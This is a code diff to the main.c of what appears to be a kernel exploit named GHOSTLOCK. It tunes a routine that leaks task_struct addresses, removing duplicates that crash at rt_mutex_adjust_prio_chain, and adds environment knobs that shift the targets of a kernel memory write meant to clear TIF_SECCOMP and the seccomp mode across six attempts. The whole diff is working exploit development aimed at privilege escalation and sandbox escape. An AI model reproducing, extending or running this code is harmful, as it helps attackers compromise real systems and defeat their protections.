@@ -1,0 +1,82 @@
+diff --git a/.pristine/src/core/main.c b/src-62374ed/src/core/main.c
+index 44e1ac1..d917cda 100644
+--- a/.pristine/src/core/main.c
++++ b/src-62374ed/src/core/main.c
+@@ -1726,6 +1726,11 @@ static void gl_build_owner_pool(void) {
+     }
+   }
+   g_owner_count = 0;
++  /* A failed leak leaves its slot UNWRITTEN (gl_owner_leaker only stores when
++   * perf_find_task() returns non-zero), so the slot can still hold the
++   * PREVIOUS pool's address -- which the "leak failed" test below then reads as
++   * a success.  Clear the array so a failed leak is visibly 0. */
++  memset(g_owner_pool, 0, sizeof(g_owner_pool));
+   /* Restart owner CONSUMPTION for this pool, not just its contents.
+    *
+    * util.c hands out owners as g_owner_pool[g_walk_seq % g_owner_count] and
+@@ -1768,6 +1773,31 @@ static void gl_build_owner_pool(void) {
+     g_owner_pool[g_owner_count++] = (uintptr_t)SLIDE_INIT_TASK;
+     pr_warning("owner pool: nothing leaked -- falling back to init_task\n");
+   }
++  /* DEDUP -- this is the +0xfa8 fix.
++   *
++   * perf_find_task() can hand the SAME task to more than one leaker (measured
++   * 2026-10-10 00:39, afu-1010_003950: a rebuilt pool printed
++   * owner[0]==owner[1]==owner[2]==0xffffff8030a4d980).  util.c consumes the
++   * pool by INDEX (g_owner_pool[g_walk_seq % g_owner_count] and the lane one
++   * past it), so a duplicate address means two walks are handed one
++   * task_struct -- and the SECOND walk to use it dies at
++   * rt_mutex_adjust_prio_chain+0xfa8 chasing the first walk's stale waiter
++   * (exactly the wall the deepest shot of the 00:03 batch hit).  Keep the
++   * FIRST occurrence of each address so every surviving slot is distinct. */
++  {
++    int n = 0;
++    for (int i = 0; i < g_owner_count; i++) {
++      int dup = 0;
++      for (int j = 0; j < n; j++) {
++        if (g_owner_pool[j] == g_owner_pool[i]) { dup = 1; break; }
++      }
++      if (!dup) g_owner_pool[n++] = g_owner_pool[i];
++    }
++    if (n != g_owner_count)
++      pr_warning("owner pool: dropped %d duplicate task(s)\n",
++                 g_owner_count - n);
++    g_owner_count = n;
++  }
+   pr_info("owner pool: %d tasks\n", g_owner_count);
+   for (int i = 0; i < g_owner_count; i++)
+     pr_info("  owner[%d]=0x%016zx\n", i, (size_t)g_owner_pool[i]);
+@@ -4747,6 +4777,8 @@ static const char *g_knob_names[] = {
+   "GHOSTLOCK_MCAST_RESTAMP",
+   "GHOSTLOCK_FAKE_SECCOMP",
+   "GHOSTLOCK_W3_MODE_VALUE",
++  "GHOSTLOCK_W3_AIM_DELTA",
++  "GHOSTLOCK_W3_MODE_ONLY",
+   "GHOSTLOCK_WITNESS_GATE",
+   "GHOSTLOCK_MCAST_SHAPE",
+   "GHOSTLOCK_MCAST_STAMP",
+@@ -5792,6 +5824,24 @@ int run_exploit(int argc, char **argv) {
+                    (size_t)w3_mode_value, (unsigned)(w3_mode_value & 0xffffffffu));
+     }
+ 
++    /* ---- GHOSTLOCK_W3_AIM_DELTA / GHOSTLOCK_W3_MODE_ONLY (2026-10-08) -------
++     * Recovered from 10c50c7: gl226 (2026-10-10) carries these two knobs, the
++     * 10-08 tree does not.  They shift the W3 aim and allow a mode-only write. */
++    int w3_aim = 0, w3_mode_only = 0;
++    {
++      const char *e = getenv("GHOSTLOCK_W3_AIM_DELTA");
++      if (e && *e) w3_aim = (int)strtol(e, NULL, 0);
++      e = getenv("GHOSTLOCK_W3_MODE_ONLY");
++      if (e && *e && strcmp(e, "0") != 0) w3_mode_only = 1;
++    }
++    if (w3_aim) {
++      flags_target = (uintptr_t)((long)flags_target + w3_aim);
++      mode_target  = (uintptr_t)((long)mode_target  + w3_aim);
++      pr_warning("W3 aim delta %+ld -> flags=0x%016zx mode=0x%016zx\n", w3_aim,
++                 (size_t)flags_target, (size_t)mode_target);
++    }
++    if (w3_mode_only) pr_warning("W3 mode-only: TIF_SECCOMP write skipped\n");
++
+     for (int attempt = 1; attempt <= 6; attempt++) {
+       pr_info("W3: TIF_SECCOMP+mode attempt %d/6\n", attempt);
+       if (attempt == 1) {
